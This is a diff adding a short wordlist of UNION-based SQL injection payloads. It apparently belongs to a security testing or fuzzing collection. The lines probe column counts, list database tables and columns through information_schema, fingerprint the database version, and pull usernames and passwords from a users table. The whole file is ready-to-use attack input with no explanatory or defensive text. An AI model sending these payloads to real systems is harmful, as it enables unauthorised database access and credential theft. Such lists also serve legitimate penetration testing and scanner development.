@@ -1,0 +1,16 @@
+# SQL Injection - UNION based payloads
+' UNION SELECT NULL--
+' UNION SELECT NULL,NULL--
+' UNION SELECT NULL,NULL,NULL--
+' UNION SELECT NULL,NULL,NULL,NULL--
+' UNION ALL SELECT NULL--
+' UNION ALL SELECT NULL,NULL--
+' UNION SELECT 1--
+' UNION SELECT 1,2--
+' UNION SELECT 1,2,3--
+' UNION SELECT 1,2,3,4--
+' UNION SELECT table_name FROM information_schema.tables--
+' UNION SELECT column_name FROM information_schema.columns WHERE table_name='users'--
+' UNION SELECT username,password FROM users--
+' UNION SELECT @@version,NULL--
+' UNION SELECT version(),NULL--
